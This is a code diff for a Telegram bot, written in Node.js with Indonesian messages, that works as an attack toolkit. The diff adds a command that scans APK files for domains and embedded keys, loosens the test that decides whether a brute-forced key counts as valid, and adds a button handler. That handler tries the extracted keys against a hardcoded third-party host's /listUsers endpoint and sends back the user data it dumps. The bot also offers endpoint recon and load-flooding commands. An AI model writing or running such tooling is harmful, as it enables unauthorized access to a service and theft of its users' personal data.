@@ -24,12 +24,12 @@ bot.onText(/^\/start(?:@\w+)?$/, async (msg) => {
   try {
     const text = [
       "daftar perintah:",
-      "/start — menu",
       "/collect <url> — recon endpoint",
       "/collectpost <url> — post probe",
       "/users <url> — ambil array user",
       "/peek <url> — lihat body mentah",
-      "/keys <url> — cari key valid dari .so terakhir",
+      "/keys <url> — cari key valid dari .so/.apk terakhir",
+      "/scanapk <file> — scan file .apk dari panel",
       "/senddb — kirim db terbaru",
       "/deobf [key] — reply file untuk decode",
       "/load <url> <count> — concurrency test",
@@ -158,7 +158,7 @@ bot.onText(/\/keys (.+)/, async (msg, match) => {
       const sep = target.includes("?") ? "&" : "?";
       const res = await client.get(`${target}${sep}key=${encodeURIComponent(k)}`);
       const body = typeof res.data === "string" ? res.data : JSON.stringify(res.data);
-      if (!/invalid key/i.test(body) && res.status === 200) {
+      if (!/invalid key/i.test(body) && !/invalid session/i.test(body) && res.status < 500) {
         hits.push({ key: k, status: res.status, body: body.slice(0, 300) });
         await bot.sendMessage(msg.chat.id, `✅ key valid: ${k}`);
         break;
@@ -172,6 +172,43 @@ bot.onText(/\/keys (.+)/, async (msg, match) => {
     const outPath = path.join(config.DB_DIR, `keys_${Date.now()}.json`);
     fs.writeFileSync(outPath, JSON.stringify(hits, null, 2));
     await bot.sendDocument(msg.chat.id, outPath, { caption: "valid keys" });
+  } catch (e) {
+    await bot.sendMessage(msg.chat.id, `err: ${e.message}`);
+  }
+});
+
+bot.onText(/\/scanapk (.+)/, async (msg, match) => {
+  if (!isOwner(msg)) return;
+  const name = match[1].trim();
+  try {
+    const full = path.join(__dirname, name);
+    if (!fs.existsSync(full)) {
+      return bot.sendMessage(msg.chat.id, `file nggak ada: ${name}`);
+    }
+    const buf = fs.readFileSync(full);
+    const hasil = extract.scanZip(buf);
+    const keys = scanKeys(buf);
+    const { jsonPath } = saveResult("apk_local", { ...hasil, keys });
+    await bot.sendDocument(msg.chat.id, jsonPath, {
+      caption: `apk scan — ${(hasil.domains || []).length} domain, ${keys.length} key`,
+    });
+
+    const list = (hasil.domains || []).slice(0, 15);
+    const buttons = list.map((d) => [{ text: d, callback_data: `collect:${d}` }]);
+    if (buttons.length) {
+      await bot.sendMessage(msg.chat.id, "pilih domain:", {
+        reply_markup: { inline_keyboard: buttons },
+      });
+    }
+
+    if (keys.length) {
+      const keyButtons = keys.slice(0, 15).map((k) => [
+        { text: `test ${k.slice(0, 20)}`, callback_data: `keytest:${k}` },
+      ]);
+      await bot.sendMessage(msg.chat.id, "kandidat key (klik buat tes ke /listUsers):", {
+        reply_markup: { inline_keyboard: keyButtons },
+      });
+    }
   } catch (e) {
     await bot.sendMessage(msg.chat.id, `err: ${e.message}`);
   }
@@ -237,13 +274,29 @@ bot.on("document", async (msg) => {
 bot.on("callback_query", async (q) => {
   if (!isOwner(q)) return;
   const data = q.data || "";
-  if (!data.startsWith("collect:")) return;
-  const domain = data.slice(8);
   try {
-    await bot.answerCallbackQuery(q.id, { text: "jalan..." });
-    const hasil = await recon.probe(`http://${domain}`);
-    const { jsonPath } = saveResult("cb", hasil);
-    await bot.sendDocument(q.message.chat.id, jsonPath, { caption: domain });
+    if (data.startsWith("collect:")) {
+      const domain = data.slice(8);
+      await bot.answerCallbackQuery(q.id, { text: "jalan..." });
+      const hasil = await recon.probe(`http://${domain}`);
+      const { jsonPath } = saveResult("cb", hasil);
+      await bot.sendDocument(q.message.chat.id, jsonPath, { caption: domain });
+      return;
+    }
+    if (data.startsWith("keytest:")) {
+      const key = data.slice(8);
+      await bot.answerCallbackQuery(q.id, { text: "tes key..." });
+      const { client } = require("./lib/http");
+      const base = "http://console.jhonaleystore.id:2306/listUsers";
+      const res = await client.get(`${base}?key=${encodeURIComponent(key)}`);
+      const body = typeof res.data === "string" ? res.data : JSON.stringify(res.data);
+      const users = extractUsers(res.data);
+      await bot.sendMessage(
+        q.message.chat.id,
+        `key ${key}\nstatus ${res.status}\nusers: ${users.length}\n${String(body).slice(0, 800)}`
+      );
+      return;
+    }
   } catch (e) {
     await bot.sendMessage(q.message.chat.id, `err: ${e.message}`);
   }
